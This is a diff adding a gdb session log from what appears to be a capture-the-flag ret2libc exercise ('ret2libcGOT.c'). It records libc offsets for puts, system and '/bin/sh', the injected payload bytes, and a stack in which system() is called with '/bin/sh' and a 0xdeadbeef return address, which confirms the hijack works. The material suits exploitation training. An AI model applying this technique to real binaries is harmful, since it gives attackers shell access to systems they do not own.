@@ -1,0 +1,22 @@
+puts_off=0x73290 system_off=0x48180 binsh_off=0x1bd0d5
+system = 0xf7dc7180
+Breakpoint 1 at 0x8048621: file ret2libcGOT.c, line 20.
+[Thread debugging using libthread_db enabled]
+Using host libthread_db library "/lib/x86_64-linux-gnu/libthread_db.so.1".
+
+Breakpoint 1, main () at ret2libcGOT.c:20
+20	    setvbuf(stdout, 0LL, 2, 0LL);
+Breakpoint 2 at 0xf7dc7180
+No surprise anymore, system disappeard QQ.
+Can you find it !?"ίχv„†„`Ϊχ )ίχ¶„Ζ„
+No surprise anymore, system disappeard QQ.
+Can you find it !?
+Breakpoint 2, 0xf7dc7180 in system () from /lib/i386-linux-gnu/libc.so.6
+eip            0xf7dc7180          0xf7dc7180 <system>
+esp            0xffffd30c          0xffffd30c
+0xffffd30c:	0xdeadbeef	0xf7f3c0d5	0x08048600	0x00000001
+0xf7f3c0d5:	"/bin/sh"
+#0  0xf7dc7180 in system () from /lib/i386-linux-gnu/libc.so.6
+#1  0xdeadbeef in ?? ()
+#2  0xf7f3c0d5 in ?? () from /lib/i386-linux-gnu/libc.so.6
+Backtrace stopped: previous frame inner to this frame (corrupt stack?)
